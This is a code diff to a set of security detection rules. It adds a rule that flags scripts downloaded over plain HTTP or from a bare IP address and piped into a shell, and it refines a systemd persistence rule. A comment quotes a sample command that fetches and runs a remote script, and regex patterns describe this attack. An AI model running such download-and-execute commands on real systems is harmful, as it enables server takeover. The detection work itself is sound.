@@ -284,6 +284,39 @@ export const RULES_PACK09: SeedRule[] = [
     mitreTechniqueIds: ["T1003.006"],
   },
   {
+    name: "A Script Was Downloaded and Piped Straight Into a Shell",
+    description: "A script fetched with curl, wget or fetch and piped directly into a shell, from a source that is not trustworthy on its face: plain HTTP, or an IP address with no name at all. Nothing is written to disk, so there is no file for an antivirus scanner to look at. This is how a Linux server is most often taken over in practice. The same shape over HTTPS to a named domain is how Docker, rustup and nvm are installed, and is deliberately NOT read here.",
+    ruleType: "pattern_match",
+    conditions: [
+      // MEASURED AS A GAP, not assumed. `curl -s http://203.0.113.9/p.sh | bash` was
+      // probed against the whole library and reached NOTHING, and a search of every
+      // rule pattern mentioning curl, wget or a pipe-to-shell confirmed why: the
+      // download-cradle rules are all PowerShell, the curl rule next door is about
+      // outbound UPLOAD, and the only other pipe-to-shell reader is scoped inside a
+      // crontab line. For the commonest way a Linux box gets owned there was no rule.
+      //
+      // Written as a NEW rule rather than a branch on an existing one because nothing
+      // owned the ground — the opposite of last release, where a rule written for the
+      // application-permission form was deleted once `Service Principal / App
+      // Registration Abuse` turned out to cover it already.
+      { field: "message", operator: "regex", value: "(?i)\\b(?:curl|wget|fetch)\\b[^\\n]{0,160}\\|[^\\n]{0,20}\\b(?:ba|z|k|da)?sh\\b" },
+      // THE SOURCE IS THE DISCRIMINATOR, and it is what keeps this from being an alert
+      // cannon. `curl -fsSL https://get.docker.com | sh` is the documented way to
+      // install Docker, and rustup and nvm say the same thing; an administrator doing
+      // that is not a finding, however much one might wish otherwise. Plain HTTP means
+      // anyone on the path chooses what runs, and a bare IP address means no name was
+      // ever registered — neither is a thing a vendor's install page tells you to do.
+      { field: "message", operator: "regex", value: "(?i)(?:http://|https?://\\d{1,3}\\.\\d{1,3}\\.\\d{1,3}\\.\\d{1,3})" },
+    ],
+    ruleLogic: { threshold: 1 },
+    timeWindowMinutes: 5,
+    outputSeverity: "high",
+    outputCategory: "Execution",
+    alertTitle: "A Downloaded Script Ran Without Touching Disk",
+    mitreTactics: ["TA0002"],
+    mitreTechniqueIds: ["T1059.004"],
+  },
+  {
     name: "Reverse Shell via Netcat",
     description: "Detects reverse shell establishment using netcat or its variants.",
     ruleType: "pattern_match",
@@ -787,6 +820,15 @@ export const RULES_PACK09: SeedRule[] = [
       // which needs "malicious"/"backdoor"/"malware") fired on a unit file being
       // written. The prose forms are kept for products that pre-label the finding.
       { field: "message", operator: "regex", value: "(?i)((?:/etc|/run|/usr/lib|/lib)/systemd/system[^\\n]{0,80}\\.(?:\\bservice|\\btimer|\\bsocket|\\bpath)|systemctl[^\\n]{0,60}(?:\\benable|\\blink|--now)|/etc/systemd/system[^\\n]{0,100}new[^\\n]{0,100}service|systemd[^\\n]{0,100}service[^\\n]{0,100}persistence)" },
+      // A PACKAGE MANAGER IS NOT THE ATTACKER. The auditd parser puts the whole record
+      // in the message, so `exe="/usr/bin/dpkg"` is readable here — and without this,
+      // every package that ships a systemd unit raised a HIGH titled "Malicious Systemd
+      // Service Unit Created". Measured: `dpkg` creating
+      // `/etc/systemd/system/node_exporter.service` fired it, which means an ordinary
+      // `apt upgrade` produces a burst of them. Writing a unit by hand with `tee`, or
+      // enabling one with `systemctl`, still fires — those are the records this rule is
+      // for, and they are what the gate asserts.
+      { field: "message", operator: "not_regex", value: "(?i)(?:exe|comm)=\"?[^\"\\n]{0,24}\\b(?:dpkg|apt|apt-get|rpm|yum|dnf|zypper|pacman|snapd|puppet|chef-client|salt-minion|cloud-init)\\b" },
       { field: "message", operator: "regex", value: "(?i)(syscall=(?:82|87|263|316|257)|\\btee\\b|\\bsed\\s|>>|\\btruncat|\\bchmod|\\bchown|\\bcreat|\\brename|\\bwrite\\b|\\bsystemctl|daemon-reload|\\benable)" },
     ],
     ruleLogic: { threshold: 1 },
